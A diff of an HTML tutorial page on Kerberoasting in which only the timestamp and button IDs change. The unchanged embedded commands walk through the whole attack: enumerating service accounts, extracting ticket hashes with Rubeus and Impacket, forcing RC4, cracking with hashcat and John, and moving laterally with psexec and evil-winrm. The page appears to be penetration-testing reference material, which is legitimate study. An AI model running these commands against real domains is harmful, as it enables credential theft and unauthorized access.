@@ -3,7 +3,7 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-12-07 Mon 09:55 -->
+<!-- 2026-12-08 Tue 21:25 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>Kerberoasting</title>
@@ -920,11 +920,11 @@ passwords set by humans, rarely rotated, and frequently over-privileged.
 <h2 id="org07ff430">1. Discovery — Find Kerberoastable Accounts</h2>
 <div class="outline-text-2" id="text-org07ff430">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_d63812aa895148afb6cd646d3550599e>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_05e3e14038c44838918380073c2caabd>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_d63812aa895148afb6cd646d3550599e=document.querySelector('button[name=btn_d63812aa895148afb6cd646d3550599e]');
-copyBtnbtn_d63812aa895148afb6cd646d3550599e.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# PowerShell — domain-joined machine\nGet-ADUser -Filter 'ServicePrincipalName -ne \"$null\"' \`\n  -Properties ServicePrincipalName | Select Name, ServicePrincipalName\n\n# PowerView\nImport-Module .\\PowerView.ps1\nGet-DomainUser -SPN | Select samaccountname, serviceprincipalname\n\n# From Linux with valid credentials\nimpacket-GetUserSPNs -dc-ip $DC_IP domain.local/user:password\n`);copyBtnbtn_d63812aa895148afb6cd646d3550599e.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_d63812aa895148afb6cd646d3550599e.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_05e3e14038c44838918380073c2caabd=document.querySelector('button[name=btn_05e3e14038c44838918380073c2caabd]');
+copyBtnbtn_05e3e14038c44838918380073c2caabd.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# PowerShell — domain-joined machine\nGet-ADUser -Filter 'ServicePrincipalName -ne \"$null\"' \`\n  -Properties ServicePrincipalName | Select Name, ServicePrincipalName\n\n# PowerView\nImport-Module .\\PowerView.ps1\nGet-DomainUser -SPN | Select samaccountname, serviceprincipalname\n\n# From Linux with valid credentials\nimpacket-GetUserSPNs -dc-ip $DC_IP domain.local/user:password\n`);copyBtnbtn_05e3e14038c44838918380073c2caabd.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_05e3e14038c44838918380073c2caabd.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -955,11 +955,11 @@ if any have paths to Domain Admin.
 <h3 id="orgffa088c">From Windows</h3>
 <div class="outline-text-3" id="text-orgffa088c">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_b44503722b664b9c9d2b15180d618ce4>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_a94400a428e543ea852193f2feaee7d8>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_b44503722b664b9c9d2b15180d618ce4=document.querySelector('button[name=btn_b44503722b664b9c9d2b15180d618ce4]');
-copyBtnbtn_b44503722b664b9c9d2b15180d618ce4.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Rubeus — most reliable, outputs hashes directly\n.\\Rubeus.exe kerberoast /outfile:hashes.txt\n\n# Specific user\n.\\Rubeus.exe kerberoast /user:SQLService /outfile:hashes.txt\n\n# PowerView\nInvoke-Kerberoast -OutputFormat Hashcat | Select-Object Hash | Out-File hashes.txt -Encoding ascii\n`);copyBtnbtn_b44503722b664b9c9d2b15180d618ce4.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_b44503722b664b9c9d2b15180d618ce4.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_a94400a428e543ea852193f2feaee7d8=document.querySelector('button[name=btn_a94400a428e543ea852193f2feaee7d8]');
+copyBtnbtn_a94400a428e543ea852193f2feaee7d8.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Rubeus — most reliable, outputs hashes directly\n.\\Rubeus.exe kerberoast /outfile:hashes.txt\n\n# Specific user\n.\\Rubeus.exe kerberoast /user:SQLService /outfile:hashes.txt\n\n# PowerView\nInvoke-Kerberoast -OutputFormat Hashcat | Select-Object Hash | Out-File hashes.txt -Encoding ascii\n`);copyBtnbtn_a94400a428e543ea852193f2feaee7d8.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a94400a428e543ea852193f2feaee7d8.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -979,11 +979,11 @@ let res = copyTextToClipboard(`# Rubeus — most reliable, outputs hashes direct
 <h3 id="orga9e66fd">From Linux</h3>
 <div class="outline-text-3" id="text-orga9e66fd">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_b7aad4200a634fa9b1bb5fc13330d627>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_75def2a85a25453083e06d83109ddcaf>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_b7aad4200a634fa9b1bb5fc13330d627=document.querySelector('button[name=btn_b7aad4200a634fa9b1bb5fc13330d627]');
-copyBtnbtn_b7aad4200a634fa9b1bb5fc13330d627.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Impacket — request and extract in one step\nimpacket-GetUserSPNs \\\n  -dc-ip $DC_IP \\\n  -request \\\n  domain.local/user:password \\\n  -outputfile hashes.txt\n\n# With NTLM hash instead of password\nimpacket-GetUserSPNs \\\n  -dc-ip $DC_IP \\\n  -request \\\n  -hashes :NTLM_HASH \\\n  domain.local/user\n`);copyBtnbtn_b7aad4200a634fa9b1bb5fc13330d627.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_b7aad4200a634fa9b1bb5fc13330d627.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_75def2a85a25453083e06d83109ddcaf=document.querySelector('button[name=btn_75def2a85a25453083e06d83109ddcaf]');
+copyBtnbtn_75def2a85a25453083e06d83109ddcaf.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Impacket — request and extract in one step\nimpacket-GetUserSPNs \\\n  -dc-ip $DC_IP \\\n  -request \\\n  domain.local/user:password \\\n  -outputfile hashes.txt\n\n# With NTLM hash instead of password\nimpacket-GetUserSPNs \\\n  -dc-ip $DC_IP \\\n  -request \\\n  -hashes :NTLM_HASH \\\n  domain.local/user\n`);copyBtnbtn_75def2a85a25453083e06d83109ddcaf.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_75def2a85a25453083e06d83109ddcaf.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1006,7 +1006,7 @@ let res = copyTextToClipboard(`# Impacket — request and extract in one step\ni
 <p>
 Hash format (Hashcat mode 13100):
 </p>
-<pre class="example" id="org181720c">
+<pre class="example" id="org6e065de">
 $krb5tgs$23$*SQLService$DOMAIN.LOCAL$domain.local/SQLService*$&lt;hash&gt;
 </pre>
 </div>
@@ -1016,11 +1016,11 @@ $krb5tgs$23$*SQLService$DOMAIN.LOCAL$domain.local/SQLService*$&lt;hash&gt;
 <h2 id="orgf72fd55">3. Offline Cracking</h2>
 <div class="outline-text-2" id="text-orgf72fd55">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_fd802e6a91db4c2e816ede57b9d273b2>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_d3498d1a52534804a86310ecbf93c435>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_fd802e6a91db4c2e816ede57b9d273b2=document.querySelector('button[name=btn_fd802e6a91db4c2e816ede57b9d273b2]');
-copyBtnbtn_fd802e6a91db4c2e816ede57b9d273b2.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Hashcat — mode 13100 for RC4 (type 23), mode 19600 for AES256\nhashcat -m 13100 hashes.txt /usr/share/wordlists/rockyou.txt\nhashcat -m 19600 hashes.txt /usr/share/wordlists/rockyou.txt\n\n# With rules\nhashcat -m 13100 hashes.txt /usr/share/wordlists/rockyou.txt --rules=best64\n\n# John\njohn hashes.txt --wordlist=/usr/share/wordlists/rockyou.txt --format=krb5tgs\n`);copyBtnbtn_fd802e6a91db4c2e816ede57b9d273b2.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_fd802e6a91db4c2e816ede57b9d273b2.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_d3498d1a52534804a86310ecbf93c435=document.querySelector('button[name=btn_d3498d1a52534804a86310ecbf93c435]');
+copyBtnbtn_d3498d1a52534804a86310ecbf93c435.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Hashcat — mode 13100 for RC4 (type 23), mode 19600 for AES256\nhashcat -m 13100 hashes.txt /usr/share/wordlists/rockyou.txt\nhashcat -m 19600 hashes.txt /usr/share/wordlists/rockyou.txt\n\n# With rules\nhashcat -m 13100 hashes.txt /usr/share/wordlists/rockyou.txt --rules=best64\n\n# John\njohn hashes.txt --wordlist=/usr/share/wordlists/rockyou.txt --format=krb5tgs\n`);copyBtnbtn_d3498d1a52534804a86310ecbf93c435.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_d3498d1a52534804a86310ecbf93c435.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1047,11 +1047,11 @@ cracks significantly faster than AES256 (type 18):
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_0c7b98e2b9214bf4b801f19e1af06879>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_0fbcabbaa18a414c98a15cc2da368866>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_0c7b98e2b9214bf4b801f19e1af06879=document.querySelector('button[name=btn_0c7b98e2b9214bf4b801f19e1af06879]');
-copyBtnbtn_0c7b98e2b9214bf4b801f19e1af06879.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Rubeus — force RC4\n.\\Rubeus.exe kerberoast /outfile:hashes.txt /tgtdeleg\n\n# Impacket — force RC4\nimpacket-GetUserSPNs -dc-ip $DC_IP domain.local/user:password \\\n  -request -outputfile hashes.txt -no-preauth\n`);copyBtnbtn_0c7b98e2b9214bf4b801f19e1af06879.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_0c7b98e2b9214bf4b801f19e1af06879.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_0fbcabbaa18a414c98a15cc2da368866=document.querySelector('button[name=btn_0fbcabbaa18a414c98a15cc2da368866]');
+copyBtnbtn_0fbcabbaa18a414c98a15cc2da368866.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Rubeus — force RC4\n.\\Rubeus.exe kerberoast /outfile:hashes.txt /tgtdeleg\n\n# Impacket — force RC4\nimpacket-GetUserSPNs -dc-ip $DC_IP domain.local/user:password \\\n  -request -outputfile hashes.txt -no-preauth\n`);copyBtnbtn_0fbcabbaa18a414c98a15cc2da368866.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_0fbcabbaa18a414c98a15cc2da368866.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1073,11 +1073,11 @@ With the service account password:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_b4cdcd593ce74da2ad92d3161395ed81>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_a1bc51dd7e334db6954c9dd0cff11962>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_b4cdcd593ce74da2ad92d3161395ed81=document.querySelector('button[name=btn_b4cdcd593ce74da2ad92d3161395ed81]');
-copyBtnbtn_b4cdcd593ce74da2ad92d3161395ed81.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Authenticate as the service account\nimpacket-psexec domain.local/SQLService:password@$TARGET\n\n# If service account is local admin on machines — lateral movement\nevil-winrm -i $TARGET -u SQLService -p password\n\n# Check BloodHound — does this account have a path to DA?\n# If GenericAll / WriteDACL / AdminTo anywhere interesting\n`);copyBtnbtn_b4cdcd593ce74da2ad92d3161395ed81.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_b4cdcd593ce74da2ad92d3161395ed81.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_a1bc51dd7e334db6954c9dd0cff11962=document.querySelector('button[name=btn_a1bc51dd7e334db6954c9dd0cff11962]');
+copyBtnbtn_a1bc51dd7e334db6954c9dd0cff11962.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Authenticate as the service account\nimpacket-psexec domain.local/SQLService:password@$TARGET\n\n# If service account is local admin on machines — lateral movement\nevil-winrm -i $TARGET -u SQLService -p password\n\n# Check BloodHound — does this account have a path to DA?\n# If GenericAll / WriteDACL / AdminTo anywhere interesting\n`);copyBtnbtn_a1bc51dd7e334db6954c9dd0cff11962.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a1bc51dd7e334db6954c9dd0cff11962.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
